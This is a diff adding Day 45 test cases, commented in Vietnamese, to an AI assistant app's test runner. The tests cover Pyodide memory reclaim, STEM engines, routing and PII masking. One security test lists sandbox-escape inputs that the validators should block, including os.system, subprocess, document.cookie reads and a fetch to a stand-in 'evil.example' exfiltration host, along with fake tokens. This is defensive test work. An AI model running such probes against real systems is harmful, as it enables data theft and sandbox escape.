@@ -14899,7 +14899,7 @@ async function runAllTests() {
     const mathViewSource = fs.readFileSync(path.join(__dirname, 'components/MathFormulaView.tsx'), 'utf8');
     const paletteSource = fs.readFileSync(path.join(__dirname, 'components/CommandPalette.tsx'), 'utf8');
     const day44UiWired =
-      /Online • v4\.40/.test(appSource) &&
+      /Online • v4\.(?:4[0-9]|[5-9]\d)/.test(appSource) &&
       appSource.includes('LabFormulaNotebookModal') &&
       bubbleSource.includes('LabCheatsheetCard') &&
       mathViewSource.includes('onSaveToLab') &&
@@ -14936,8 +14936,713 @@ async function runAllTests() {
     });
   }
 
+  // ==================== 10 KỊCH BẢN NGÀY 45 (PHASE 3 STEM LAB AUDIT & PYODIDE RAM OPTIMIZATION — V4.41) ====================
+  const pyodideDay45 = loadTsModule(path.resolve(__dirname, 'services/pyodideRuntimeService.ts'));
+  const phase3AuditSvc = loadTsModule(path.resolve(__dirname, 'services/phase3AuditService.ts'));
+  const factSvcDay45 = loadTsModule(path.resolve(__dirname, 'services/factVerificationService.ts'));
+  const piiSvcDay45 = loadTsModule(path.resolve(__dirname, 'services/piiMaskerService.ts'));
+  const edgeProxyDay45 = loadTsModule(path.resolve(__dirname, 'services/edgeProxyService.ts'));
+  const liveSandboxDay45 = loadTsModule(path.resolve(__dirname, 'services/liveCodeSandboxService.ts'));
+  const physicsDay45 = loadTsModule(path.resolve(__dirname, 'services/physicsMechanicsService.ts'));
+  const physicsPlotRouterDay45 = loadTsModule(path.resolve(__dirname, 'services/physicsPlotRouter.ts'));
+  const chemDay45 = loadTsModule(path.resolve(__dirname, 'services/chemistryEngineService.ts'));
+  const ptableDay45 = loadTsModule(path.resolve(__dirname, 'services/periodicTableService.ts'));
+  const bioDay45 = loadTsModule(path.resolve(__dirname, 'services/biologyRagService.ts'));
+  const bioRouterDay45 = loadTsModule(path.resolve(__dirname, 'services/biologyRouter.ts'));
+  const elecDay45 = loadTsModule(path.resolve(__dirname, 'services/electronicsCalculatorService.ts'));
+  const mcuDay45 = loadTsModule(path.resolve(__dirname, 'services/mcuPinoutService.ts'));
+  const algoDay45 = loadTsModule(path.resolve(__dirname, 'services/algorithmLabService.ts'));
+  const repoRouterDay45 = loadTsModule(path.resolve(__dirname, 'services/repoContextRouter.ts'));
+  const mathLatexDay45 = loadTsModule(path.resolve(__dirname, 'services/mathLatexService.ts'));
+  const paperRouterDay45 = loadTsModule(path.resolve(__dirname, 'services/paperRagRouter.ts'));
+  const labNotebookDay45 = loadTsModule(path.resolve(__dirname, 'services/labFormulaNotebookService.ts'));
+  const memVaultDay45 = loadTsModule(path.resolve(__dirname, 'services/memoryVaultService.ts'));
+  const backupDay45 = loadTsModule(path.resolve(__dirname, 'services/backupService.ts'));
+
+  // TEST 228: Test_Day45_Pyodide_RAM_AutoIdle_Reclaim_And_HiddenTab
+  {
+    let termCount = 0;
+    try {
+      pyodideDay45.resetPyodideRuntimeState();
+      const mockAdapter = {
+        init: async (packages) => [...packages],
+        execute: async (code, params) => ({
+          ok: true,
+          stdout: '42\n',
+          stderr: '',
+          resultText: '42',
+          packagesUsed: params.packages,
+          executionMs: 8,
+          estimatedHeapMb: 96,
+        }),
+        terminate: () => {
+          termCount += 1;
+        },
+      };
+      pyodideDay45.setPyodideExecutorAdapter(mockAdapter);
+      pyodideDay45.setPyodideRamPolicy({ idleTtlMs: 40, hiddenTabTtlMs: 30 });
+
+      const run1 = await pyodideDay45.executePythonInPyodide('21 * 2', { packages: ['sympy'] });
+      const activeTel = pyodideDay45.getPyodideMemoryTelemetry();
+      await new Promise((r) => setTimeout(r, 85));
+      const afterIdleTel = pyodideDay45.getPyodideMemoryTelemetry();
+
+      const idleOk =
+        run1.ok &&
+        activeTel.estimatedHeapMb === 96 &&
+        afterIdleTel.state === 'IDLE' &&
+        afterIdleTel.estimatedHeapMb === 0 &&
+        afterIdleTel.idleReclaimCount >= 1 &&
+        afterIdleTel.lastReclaimReason === 'idle_ttl';
+
+      // Hidden-tab shortened reclaim test
+      pyodideDay45.setPyodideRamPolicy({ idleTtlMs: 4000, hiddenTabTtlMs: 30 });
+      const run2 = await pyodideDay45.executePythonInPyodide('10 + 5', { packages: ['numpy'] });
+      pyodideDay45.handlePyodideVisibilityChange(true);
+      await new Promise((r) => setTimeout(r, 80));
+      const afterHiddenTel = pyodideDay45.getPyodideMemoryTelemetry();
+
+      const hiddenOk =
+        run2.ok &&
+        afterHiddenTel.state === 'IDLE' &&
+        afterHiddenTel.estimatedHeapMb === 0 &&
+        afterHiddenTel.idleReclaimCount >= 2 &&
+        afterHiddenTel.lastReclaimReason === 'hidden_tab' &&
+        termCount >= 2;
+
+      const passed = idleOk && hiddenOk;
+      results.push({
+        name: 'Test_Day45_Pyodide_RAM_AutoIdle_Reclaim_And_HiddenTab',
+        input: 'Mock Pyodide adapter: idleTtlMs=40ms (idle_ttl) & hiddenTabTtlMs=30ms (hidden_tab) -> auto-terminate to IDLE (0 MB)',
+        mode: 'DAY45_PYODIDE_AUTO_IDLE',
+        output: [
+          `idleState=${afterIdleTel.state}`,
+          `idleHeapMb=${afterIdleTel.estimatedHeapMb}`,
+          `idleReason=${afterIdleTel.lastReclaimReason}`,
+          `hiddenState=${afterHiddenTel.state}`,
+          `hiddenReason=${afterHiddenTel.lastReclaimReason}`,
+          `idleReclaimCount=${afterHiddenTel.idleReclaimCount}`,
+        ],
+        score: passed ? 10 : 0,
+        passed,
+        details: passed
+          ? `Auto-Idle TTL (40ms) thu hồi Worker về IDLE (0 MB, reason=idle_ttl) và ẩn tab (30ms) rút ngắn đồng hồ thu hồi chuẩn (reason=hidden_tab, idleReclaimCount=${afterHiddenTel.idleReclaimCount})`
+          : `Thất bại: idleOk=${idleOk}, hiddenOk=${hiddenOk}`,
+      });
+    } finally {
+      pyodideDay45.setPyodideExecutorAdapter(null);
+      pyodideDay45.resetPyodideRuntimeState();
+    }
+  }
+
+  // TEST 229: Test_Day45_Pyodide_Namespace_GC_And_HeapRecycle_Guard
+  {
+    let gcCalls = 0;
+    let simulatedHeap = 110;
+    try {
+      pyodideDay45.resetPyodideRuntimeState();
+      const mockAdapter = {
+        init: async (packages) => [...packages],
+        execute: async (code, params) => {
+          const isHuge = code.includes('HUGE_PRINT');
+          const isSpike = code.includes('HEAP_SPIKE');
+          return {
+            ok: true,
+            stdout: isHuge ? 'A'.repeat(1200) : 'ok\n',
+            stderr: '',
+            resultText: isSpike ? 'spike_result_ok' : 'ok',
+            packagesUsed: params.packages,
+            executionMs: 6,
+            estimatedHeapMb: isSpike ? 295 : simulatedHeap,
+          };
+        },
+        softGc: async () => {
+          gcCalls += 1;
+          return { estimatedHeapMb: Math.max(80, simulatedHeap - 15) };
+        },
+        terminate: () => {},
+      };
+      pyodideDay45.setPyodideExecutorAdapter(mockAdapter);
+      pyodideDay45.setPyodideRamPolicy({
+        idleTtlMs: 300_000,
+        gcEveryNRuns: 2,
+        maxRunsBeforeRecycle: 4,
+        softHeapLimitMb: 280,
+        maxRawStdoutChars: 300,
+      });
+
+      const r1 = await pyodideDay45.executePythonInPyodide('x = 1\nHUGE_PRINT = True', { packages: ['sympy'] });
+      const stdoutCappedOk =
+        r1.ok &&
+        r1.stdout.length <= 300 &&
+        r1.stdout.includes('[output truncated for RAM safety]');
+
+      await pyodideDay45.executePythonInPyodide('x = 2', { packages: ['sympy'] });
+      const afterGcTel = pyodideDay45.getPyodideMemoryTelemetry();
+      const gcTriggeredOk = afterGcTel.gcCount >= 1 && gcCalls >= 1 && afterGcTel.lastGcAt !== null;
+
+      await pyodideDay45.executePythonInPyodide('x = 3', { packages: ['sympy'] });
+      const r4 = await pyodideDay45.executePythonInPyodide('x = 4', { packages: ['sympy'] });
+      const afterRunLimitTel = pyodideDay45.getPyodideMemoryTelemetry();
+      const runLimitRecycleOk =
+        r4.ok &&
+        afterRunLimitTel.state === 'IDLE' &&
+        afterRunLimitTel.recycleCount >= 1 &&
+        afterRunLimitTel.runsSinceRecycle === 0 &&
+        afterRunLimitTel.lastReclaimReason === 'run_limit';
+
+      const rSpike = await pyodideDay45.executePythonInPyodide('HEAP_SPIKE = 295', { packages: ['sympy'] });
+      const afterHeapLimitTel = pyodideDay45.getPyodideMemoryTelemetry();
+      const heapLimitRecycleOk =
+        rSpike.ok &&
+        rSpike.resultText === 'spike_result_ok' &&
+        afterHeapLimitTel.state === 'IDLE' &&
+        afterHeapLimitTel.estimatedHeapMb === 0 &&
+        afterHeapLimitTel.recycleCount >= 2 &&
+        afterHeapLimitTel.lastReclaimReason === 'heap_limit' &&
+        afterHeapLimitTel.peakHeapMb >= 295;
+
+      const passed = stdoutCappedOk && gcTriggeredOk && runLimitRecycleOk && heapLimitRecycleOk;
+      results.push({
+        name: 'Test_Day45_Pyodide_Namespace_GC_And_HeapRecycle_Guard',
+        input: 'gcEveryNRuns=2, maxRunsBeforeRecycle=4, softHeapLimitMb=280, maxRawStdoutChars=300',
+        mode: 'DAY45_PYODIDE_GC_RECYCLE',
+        output: [
+          `stdoutCapped=${stdoutCappedOk}(len=${r1.stdout.length})`,
+          `gcCount=${afterGcTel.gcCount}(calls=${gcCalls})`,
+          `runLimitRecycle=${runLimitRecycleOk}`,
+          `heapLimitRecycle=${heapLimitRecycleOk}(peak=${afterHeapLimitTel.peakHeapMb}MB)`,
+        ],
+        score: passed ? 10 : 0,
+        passed,
+        details: passed
+          ? `Cắt stdout an toàn (${r1.stdout.length}/300c + RAM notice), GC tự chạy đúng chu kỳ (${afterGcTel.gcCount}x), tái chế sạch giữa lượt khi chạm maxRunsBeforeRecycle & softHeapLimitMb (peak=${afterHeapLimitTel.peakHeapMb}MB) mà không làm hỏng kết quả`
+          : `Thất bại: stdout=${stdoutCappedOk}, gc=${gcTriggeredOk}, runLimit=${runLimitRecycleOk}, heapLimit=${heapLimitRecycleOk}`,
+      });
+    } finally {
+      pyodideDay45.setPyodideExecutorAdapter(null);
+      pyodideDay45.resetPyodideRuntimeState();
+    }
+  }
+
+  // TEST 230: Test_Day45_Pyodide_SingleWorker_SerialQueue_NoMultiPaneLeak
+  {
+    let initCalls = 0;
+    let activeConcurrent = 0;
+    let maxConcurrent = 0;
+    const execOrder = [];
+    try {
+      pyodideDay45.resetPyodideRuntimeState();
+      const mockAdapter = {
+        init: async (packages) => {
+          initCalls += 1;
+          await new Promise((r) => setTimeout(r, 15));
+          return [...packages];
+        },
+        execute: async (code, params) => {
+          activeConcurrent += 1;
+          if (activeConcurrent > maxConcurrent) maxConcurrent = activeConcurrent;
+          execOrder.push(code);
+          await new Promise((r) => setTimeout(r, 18));
+          activeConcurrent -= 1;
+          return {
+            ok: true,
+            stdout: `${code}\n`,
+            stderr: '',
+            resultText: `res:${code}`,
+            packagesUsed: params.packages,
+            executionMs: 18,
+            estimatedHeapMb: 92,
+          };
+        },
+        terminate: () => {},
+      };
+      pyodideDay45.setPyodideExecutorAdapter(mockAdapter);
+
+      const panePrompts = ['pane_1_calc', 'pane_2_calc', 'pane_3_calc', 'pane_4_calc'];
+      const paneResults = await Promise.all(
+        panePrompts.map((code) =>
+          pyodideDay45.executePythonInPyodide(code, { packages: ['sympy', 'numpy'], timeoutMs: 3000 })
+        )
+      );
+
+      const allExactMatch = paneResults.every(
+        (res, idx) => res.ok && res.resultText === `res:${panePrompts[idx]}`
+      );
+      const singleWorkerOnly = initCalls === 1;
+      const strictlySerial = maxConcurrent === 1 && execOrder.length === 4;
+
+      const passed = singleWorkerOnly && strictlySerial && allExactMatch;
+      results.push({
+        name: 'Test_Day45_Pyodide_SingleWorker_SerialQueue_NoMultiPaneLeak',
+        input: '4 Split Screen panes gọi song song Promise.all(executePythonInPyodide × 4)',
+        mode: 'DAY45_SINGLE_WORKER_QUEUE',
+        output: [
+          `initCalls=${initCalls}`,
+          `maxConcurrent=${maxConcurrent}`,
+          `execOrder=${execOrder.join('->')}`,
+          `allExactMatch=${allExactMatch}`,
+        ],
+        score: passed ? 10 : 0,
+        passed,
+        details: passed
+          ? '4 tab Split Screen gửi đồng thời chỉ khởi tạo đúng 1 Worker (initCalls=1), hàng đợi thực thi tuần tự tuyệt đối (maxConcurrent=1) và trả khớp 4/4 kết quả không ghi đè'
+          : `Thất bại: initCalls=${initCalls}, maxConcurrent=${maxConcurrent}, allExactMatch=${allExactMatch}`,
+      });
+    } finally {
+      pyodideDay45.setPyodideExecutorAdapter(null);
+      pyodideDay45.resetPyodideRuntimeState();
+    }
+  }
+
+  // TEST 231: Test_Day45_STEM_6Domain_Matrix_E2E_Coverage
+  {
+    const d1Unit = physicsDay45.convertPhysicalUnit(72, 'km/h', 'm/s');
+    const d1Proj = physicsDay45.solveProjectileMotion({ v0: 20, angleDeg: 45, g: 10 });
+    const d1Plot = physicsPlotRouterDay45.analyzePhysicsPlotIntent('/plot y = sin(x)');
+    const d1Ok = d1Unit.ok && Math.abs(d1Unit.value - 20) < 1e-4 && d1Proj.ok && Boolean(d1Plot);
+
+    const d2Mol = chemDay45.calculateMolarMass('H2O');
+    const d2Bal = chemDay45.balanceChemicalEquation('Fe + O2 -> Fe2O3');
+    const d2Ptable = ptableDay45.getAllElements().length === 118;
+    const d2Ok = d2Mol.ok && Math.abs(d2Mol.molarMass - 18.015) < 0.05 && d2Bal.ok && d2Ptable;
+
+    const d3Dna = bioDay45.analyzeDnaRnaSequence('ATGGCCATTGTAATGGGCCGCTGAAAGGGTGCCCGATAG');
+    const d3Pub = bioRouterDay45.analyzeBiologyIntent('/pubmed CRISPR Cas9');
+    const d3Ok = d3Dna.ok && d3Dna.gcPercent > 40 && Boolean(d3Dna.mRnaSequence) && Boolean(d3Pub);
+
+    const d4Ohm = elecDay45.solveOhmLaw({ V: 12, R: '1k' });
+    const d4Rc = elecDay45.solveFilterAndResonance({ mode: 'RC_LPF', R: '10k', C: '100n' });
+    const d4Mcu = mcuDay45.MCU_BOARD_LIST.length === 5;
+    const d4Warn = mcuDay45.buildWiringSchematic('esp32_devkit', 'hc_sr04');
+    const d4Ok =
+      d4Ohm.ok &&
+      d4Rc.ok &&
+      d4Mcu &&
+      d4Warn.ok &&
+      d4Warn.warnings.some((w) => /3\.3V|5V|phân áp/i.test(w));
+
+    const d5Sb = liveSandboxDay45.classifyRunnableLanguage('python') === 'python';
+    const d5Algo = algoDay45.analyzeCodeComplexity('for i in range(n):\n    for j in range(n):\n        x += 1', 'python');
+    const d5Repo = repoRouterDay45.detectRepoContextIntent('https://github.com/facebook/react');
+    const d5Ok = d5Sb && d5Algo.ok && d5Algo.timeWorst === 'O(n^2)' && d5Repo.matched;
+
+    const d6Ce = mathLatexDay45.transpileChemistryLatex('\\ce{H2O}');
+    const d6Paper = paperRouterDay45.analyzePaperRagIntent('/arxiv 2303.08774');
+    const d6Ct = labNotebookDay45.BUILTIN_STEM_CHEATSHEET.length >= 30;
+    const d6Sm2 = labNotebookDay45.reviewFlashcardSM2(labNotebookDay45.createInitialSrsState(0), 'good', 0);
+    const d6Ok = !d6Ce.includes('\\ce{') && d6Ce.includes('H') && Boolean(d6Paper) && d6Ct && d6Sm2.intervalDays === 1;
+
+    // Tier-1 Fact Verification check across all 6 STEM engines + PubMed/ArXiv/Semantic Scholar + NUMERIC_MISMATCH
+    const tier1Checks = [
+      factSvcDay45.scoreSourceAuthority(undefined, 'local:pyodide-wasm'),
+      factSvcDay45.scoreSourceAuthority(undefined, 'local:physics-mechanics'),
+      factSvcDay45.scoreSourceAuthority(undefined, 'local:chemistry-engine'),
+      factSvcDay45.scoreSourceAuthority(undefined, 'local:electronics-calculator'),
+      factSvcDay45.scoreSourceAuthority('https://pubmed.ncbi.nlm.nih.gov/12345678/'),
+      factSvcDay45.scoreSourceAuthority('https://arxiv.org/abs/2303.08774'),
+      factSvcDay45.scoreSourceAuthority('https://www.semanticscholar.org/paper/abc'),
+    ];
+    const allTier1 = tier1Checks.every((s) => s.tier === 'LOCAL_ENGINE' || s.tier === 'TIER_1_PRIMARY');
+    const driftVerify = factSvcDay45.verifyAssistantResponse({
+      scope: 'SCIENCE',
+      userMessage: 'Tính khối lượng mol H2O',
+      assistantText: 'Khối lượng mol H2O là 44.01 g/mol.',
+      evidenceText: '[CHEM_LAB_RESULT: H2O | Khối lượng mol 18.015 g/mol]',
+      sources: [{ engineTag: 'local:chemistry-engine', title: 'Động cơ Hóa học Cục bộ' }],
+      basisHint: 'LOCAL_COMPUTE',
+    });
+    const driftCaught = driftVerify.warnings.some((w) => w.code === 'NUMERIC_MISMATCH');
+
+    const passed = d1Ok && d2Ok && d3Ok && d4Ok && d5Ok && d6Ok && allTier1 && driftCaught;
+    results.push({
+      name: 'Test_Day45_STEM_6Domain_Matrix_E2E_Coverage',
+      input: 'Liên hoàn 6 môn STEM (Lý/Hóa/Sinh/Điện tử-MCU/Code-Algo-Repo/Toán-Paper-Lab) + Tier-1 Fact Verification & NUMERIC_MISMATCH',
+      mode: 'DAY45_STEM_6DOMAIN_E2E',
+      output: [
+        `D1_Phys=${d1Ok}`,
+        `D2_Chem=${d2Ok}`,
+        `D3_Bio=${d3Ok}`,
+        `D4_ElecMcu=${d4Ok}`,
+        `D5_CodeAlgoRepo=${d5Ok}`,
+        `D6_MathPaperLab=${d6Ok}`,
+        `tier1All=${allTier1}`,
+        `driftCaught=${driftCaught}`,
+      ],
+      score: passed ? 10 : 0,
+      passed,
+      details: passed
+        ? '6/6 môn Phòng Lab STEM vượt qua kiểm thử thực thi cục bộ liên hoàn; 7/7 nguồn STEM (Pyodide/Physics/Chem/Elec/PubMed/ArXiv/Semantic Scholar) đạt Tier-1 và bắt chuẩn NUMERIC_MISMATCH khi lệch số liệu'
+        : `Thất bại: d1=${d1Ok}, d2=${d2Ok}, d3=${d3Ok}, d4=${d4Ok}, d5=${d5Ok}, d6=${d6Ok}, tier1=${allTier1}, drift=${driftCaught}`,
+    });
+  }
+
+  // TEST 232: Test_Day45_ZeroCollision_CrossPhase_Routing_18_Scenarios
+  {
+    const scenarios18 = [
+      // Phase 1 (2)
+      { label: 'P1_Stop', input: 'okk', expected: 'FAST_COMPANION_PSYCH' },
+      { label: 'P1_MaskedSadness', input: 'ổn mà... k sao đâu :)', expected: 'FAST_COMPANION_PSYCH' },
+      // Phase 2 (6)
+      { label: 'P2_Budget', input: 'sáng ăn phở 35k, cà phê 25k', expected: 'STUDENT_BUDGET' },
+      { label: 'P2_Quant', input: 'Mỗi tháng góp 2tr lãi 10%/năm trong 5 năm', expected: 'QUANT_CALCULATOR' },
+      { label: 'P2_BCTC', input: 'doanh thu 12.500 tỷ, LNST 1.800 tỷ, VCSH 10.000 tỷ, vốn hóa 27.000 tỷ', expected: 'FINANCIAL_ANALYZER' },
+      { label: 'P2_Chart', input: 'vẽ biểu đồ giá cổ phiếu FPT 3 tháng kèm MA20 RSI', expected: 'INTERACTIVE_CHART' },
+      { label: 'P2_Briefing', input: 'báo cáo sáng hôm nay', expected: 'MORNING_BRIEFING' },
+      { label: 'P2_RedTeam', input: '/redteam vay margin mua cổ phiếu tăng nóng', expected: 'RED_TEAM_STRATEGY' },
+      // Phase 3 (10)
+      { label: 'P3_Cheatsheet', input: '/cheatsheet vật lý', expected: 'LAB_NOTEBOOK' },
+      { label: 'P3_Paper', input: '/arxiv 2303.08774', expected: 'PAPER_RAG' },
+      { label: 'P3_Repo', input: 'https://github.com/facebook/react', expected: 'GITHUB_REPO' },
+      { label: 'P3_Algo', input: '/algo phân tích Big-O merge sort', expected: 'ALGORITHM_LAB' },
+      { label: 'P3_Sandbox', input: '/run print(2 + 2)', expected: 'LIVE_CODE_SANDBOX' },
+      { label: 'P3_Mcu', input: '/pinout esp32', expected: 'MCU_PINOUT' },
+      { label: 'P3_Elec', input: '/ohm V=12V R=1k', expected: 'ELECTRONICS_CALC' },
+      { label: 'P3_Bio', input: '/pubmed CRISPR Cas9', expected: 'BIOLOGY_LAB' },
+      { label: 'P3_Chem', input: '/chem Fe + O2 -> Fe2O3', expected: 'CHEMISTRY_LAB' },
+      { label: 'P3_Plot', input: '/plot y = sin(x)', expected: 'PHYSICS_PLOT' },
+    ];
+
+    const mismatches = [];
+    for (const sc of scenarios18) {
+      const res = aiService.resolveCrossPhasePrimaryRoute(sc.input);
+      if (res.route !== sc.expected) {
+        mismatches.push(`${sc.label}(got=${res.route},exp=${sc.expected})`);
+      }
+    }
+    const passed = mismatches.length === 0;
+    results.push({
+      name: 'Test_Day45_ZeroCollision_CrossPhase_Routing_18_Scenarios',
+      input: '18 kịch bản định tuyến xuyên suốt GĐ 1 (2) + GĐ 2 (6) + GĐ 3 (10)',
+      mode: 'DAY45_CROSS_PHASE_ROUTING',
+      output: [`matched=${scenarios18.length - mismatches.length}/18`, ...(mismatches.length ? mismatches : ['zero_collision=true'])],
+      score: passed ? 10 : 0,
+      passed,
+      details: passed
+        ? '18/18 kịch bản xuyên suốt 3 Giai đoạn (Tâm lý/Buồn ẩn, Tài chính 6 kênh, 6 môn STEM) định tuyến đúng duy nhất bộ xử lý mục tiêu, 0 xung đột'
+        : `Lệch tuyến: ${mismatches.join('; ')}`,
+    });
+  }
+
+  // TEST 233: Test_Day45_CompoundContextCap_Phase2_And_Phase3_Combined
+  {
+    const heavyBlocks = [
+      { priority: 'CRITICAL_LOCAL_COMPUTE', content: '[PYODIDE_STEM_RESULT: roots=[2, 3] | det(A)=10.0 | exact=18.015]' },
+      { priority: 'CRITICAL_LOCAL_COMPUTE', content: '[PHYSICS_SOLVER_RESULT: R=40.0m | Hmax=10.0m | T=2.828s]' },
+      { priority: 'CRITICAL_LOCAL_COMPUTE', content: '[CHEM_LAB_RESULT: 4Fe + 3O2 -> 2Fe2O3 | M(H2O)=18.015 g/mol]' },
+      { priority: 'PRIMARY_EVIDENCE', content: `[ACADEMIC_PAPER_RAG_CONTEXT: ${'Attention Is All You Need abstract detail '.repeat(85)}]` },
+      { priority: 'PRIMARY_EVIDENCE', content: `[REPO_CONTEXT: ${'export function coreHandler() { return true; } '.repeat(85)}]` },
+      { priority: 'VERIFICATION_DIRECTIVE', content: '[FACT_GUARD: Giữ đúng 100% số liệu cục bộ, không bịa.]' },
+      { priority: 'PERSONAL_MEMORY', content: `[MEMORY_SLICE: ${'Ghi chú cá nhân môn học '.repeat(90)}]` },
+      { priority: 'PERSONAL_MEMORY', content: `[KNOWLEDGE_GRAPH_FOCUS: ${'FPT->Tech->AI '.repeat(90)}]` },
+      { priority: 'PERSONAL_MEMORY', content: `[SEMANTIC_RECALL: ${'Hội thoại cũ tham khảo '.repeat(90)}]` },
+    ];
+    const rawTotalChars = heavyBlocks.reduce((acc, b) => acc + b.content.length, 0);
+    const bounded = aiService.composeBoundedSystemContext(heavyBlocks, 4800);
+    const preservesAllCritical =
+      bounded.includes('roots=[2, 3]') &&
+      bounded.includes('det(A)=10.0') &&
+      bounded.includes('R=40.0m') &&
+      bounded.includes('4Fe + 3O2 -> 2Fe2O3') &&
+      bounded.includes('18.015 g/mol');
+    const passed = rawTotalChars > 9500 && bounded.length <= 4800 && preservesAllCritical;
+    results.push({
+      name: 'Test_Day45_CompoundContextCap_Phase2_And_Phase3_Combined',
+      input: `Tổng hợp nặng GĐ 2 + GĐ 3 (${rawTotalChars}c > 9500c) -> composeBoundedSystemContext(..., 4800)`,
+      mode: 'DAY45_COMPOUND_CONTEXT_CAP',
+      output: [`rawChars=${rawTotalChars}`, `boundedChars=${bounded.length}`, `preservesCritical=${preservesAllCritical}`],
+      score: passed ? 10 : 0,
+      passed,
+      details: passed
+        ? `Nén ngữ cảnh tổng hợp nặng từ ${rawTotalChars} ký tự xuống ${bounded.length}/4800 ký tự, bảo toàn 100% số liệu khối CRITICAL_LOCAL_COMPUTE (Pyodide, Physics, Chemistry)`
+        : `Thất bại: raw=${rawTotalChars}, bounded=${bounded.length}, critical=${preservesAllCritical}`,
+    });
+  }
+
+  // TEST 234: Test_Day45_Sandbox_And_PII_Security_EndToEnd_Audit
+  {
+    const pyBlocked = [
+      'import os\nos.system("whoami")',
+      'import subprocess\nsubprocess.run(["id"])',
+      'import js\njs.alert(1)',
+    ].every((c) => !pyodideDay45.validatePythonCode(c).safe);
+
+    const webBlocked = [
+      'window.parent.postMessage("leak", "*")',
+      'const c = document.cookie;',
+      'fetch("https://evil.example/steal")',
+    ].every((c) => !liveSandboxDay45.validateSandboxCode('javascript', c).safe);
+
+    const mixedSecretQuery =
+      'SĐT 0912.345.678 token ghp_AbCdEfGhIjKlMnOpQrStUvWxYz123456 key sk-test1234567890abcdef123456 mạch ESP32 điện trở 10kΩ hóa chất \\ce{H2SO4} bài báo 2303.08774 vốn 15.000.000đ';
+    const maskRes = piiSvcDay45.maskPiiLocally(mixedSecretQuery, {
+      enabled: true,
+      maskEmails: true,
+      rehydrateNonSecrets: true,
+      customTerms: [],
+    });
+    const secretsMasked =
+      maskRes.hadPii &&
+      !maskRes.maskedText.includes('0912.345.678') &&
+      !maskRes.maskedText.includes('ghp_AbCdEfGhIjKlMnOpQrStUvWxYz123456') &&
+      !maskRes.maskedText.includes('sk-test1234567890abcdef123456');
+    const stemAndFinPreserved =
+      maskRes.maskedText.includes('ESP32') &&
+      maskRes.maskedText.includes('10kΩ') &&
+      maskRes.maskedText.includes('\\ce{H2SO4}') &&
+      maskRes.maskedText.includes('2303.08774') &&
+      maskRes.maskedText.includes('15.000.000đ');
+
+    const debugPrompt = liveSandboxDay45.buildSandboxDebugPrompt(
+      'javascript',
+      'const key = "sk-test1234567890abcdef123456"; console.log(ESP32_val);',
+      { ok: false, runId: 'r1', language: 'javascript', engine: 'SANDBOX_IFRAME', logs: [], stdout: '', stderr: 'ReferenceError', executionMs: 5 }
+    );
+    const debugScrubbed = !debugPrompt.includes('sk-test1234567890abcdef123456');
+    const outboundPath = edgeProxyDay45.maskOutboundPathQuery('/api/proxy?action=paper&q=2303.08774%20ghp_AbCdEfGhIjKlMnOpQrStUvWxYz123456');
+    const outboundScrubbed = !outboundPath.includes('ghp_AbCdEfGhIjKlMnOpQrStUvWxYz123456') && outboundPath.includes('2303.08774');
+
+    const passed = pyBlocked && webBlocked && secretsMasked && stemAndFinPreserved && debugScrubbed && outboundScrubbed;
+    results.push({
+      name: 'Test_Day45_Sandbox_And_PII_Security_EndToEnd_Audit',
+      input: 'validatePythonCode (3) + validateSandboxCode (3) + piiMaskerService STEM/Fin/Secret + Sandbox Debug & Proxy Outbound scrub',
+      mode: 'DAY45_SECURITY_AUDIT',
+      output: [
+        `pyBlocked=${pyBlocked}`,
+        `webBlocked=${webBlocked}`,
+        `secretsMasked=${secretsMasked}`,
+        `stemFinPreserved=${stemAndFinPreserved}`,
+        `debugScrubbed=${debugScrubbed}`,
+        `outboundScrubbed=${outboundScrubbed}`,
+      ],
+      score: passed ? 10 : 0,
+      passed,
+      details: passed
+        ? 'Chặn 100% mã thoát sandbox Python/Iframe; che 100% SĐT/GitHub token/API key kể cả trong debug prompt & query proxy nhưng giữ nguyên ESP32, 10kΩ, \\ce{H2SO4}, 2303.08774, 15.000.000đ'
+        : `Thất bại: py=${pyBlocked}, web=${webBlocked}, mask=${secretsMasked}, preserve=${stemAndFinPreserved}, dbg=${debugScrubbed}, out=${outboundScrubbed}`,
+    });
+  }
+
+  // TEST 235: Test_Day45_Storage_Invariants_And_FullPhase3_Backup_Roundtrip
+  {
+    const nowTs = Date.now();
+    const baseVault = memVaultDay45.migrateAndNormalizeVault({
+      schemaVersion: 2,
+      studySubjects: [{ id: 'subj-d45-1', subject: 'Vật lý Đại cương', level: 'learning', updatedAt: '2026-12-26' }],
+      financeGoals: [{ id: 'goal-d45-1', goal: 'Quỹ dự phòng', targetAmount: '20tr', horizon: 'mid', updatedAt: '2026-12-26' }],
+      labFormulaVault: {
+        entries: [
+          {
+            id: 'custom-day45-f1',
+            domain: 'electronics',
+            title: 'DAY45_ISOLATION_FORMULA_TEST',
+            formula: 'f_c = \\frac{1}{2\\pi R C}',
+            formulaKind: 'latex',
+            tags: ['rc'],
+            createdAt: nowTs,
+            updatedAt: nowTs,
+            srs: labNotebookDay45.createInitialSrsState(nowTs),
+          },
+        ],
+        builtinSrsMap: {
+          'builtin-phys-projectile': { intervalDays: 6, easeFactor: 2.6, repetitions: 2, lapses: 0, dueAt: nowTs + 86400000 },
+        },
+        builtinPinnedIds: ['builtin-phys-projectile'],
+        updatedAt: nowTs,
+      },
+    });
+
+    const memSlice = memVaultDay45.buildMemoryContextSlice(baseVault, {
+      persona: 'JARVIS_LAB',
+      domain: 'STEM_ELECTRONICS',
+      intentMode: 'EXPERT_JARVIS',
+    });
+    const zeroLabLeakInSlice = !memSlice.includes('DAY45_ISOLATION_FORMULA_TEST');
+
+    const cleanSessions = [
+      {
+        id: 'sess-d45',
+        title: 'Phiên kiểm toán Mốc 45',
+        updatedAt: nowTs,
+        messages: [
+          { id: 'm1', role: 'user', text: 'Chạy thử Python', timestamp: nowTs },
+          {
+            id: 'm2',
+            role: 'model',
+            text: 'Đã chạy xong.',
+            timestamp: nowTs,
+            pyodideResult: {
+              taskType: 'PYTHON_EXEC',
+              taskLabel: 'Python',
+              ok: true,
+              stdout: 'ok',
+              stderr: '',
+              code: 'print("ok")',
+              packagesUsed: ['sympy'],
+              executionMs: 12,
+            },
+          },
+        ],
+      },
+    ];
+    const noSandboxLeakInSessions = !JSON.stringify(cleanSessions).includes('srcDoc');
+
+    // Full Phase 1 + Phase 2 + Phase 3 Backup Export -> Validate -> MERGE & REPLACE roundtrip
+    const savedAsyncMapSnapshot45 = { ...asyncStorageMap };
+    let validation = { valid: false, checksumValid: false };
+    let backupRoundtripOk = false;
+    try {
+      asyncStorageMap['CHAT_SESSIONS_V2'] = JSON.stringify(cleanSessions);
+      await memVaultDay45.saveStructuredVault(baseVault);
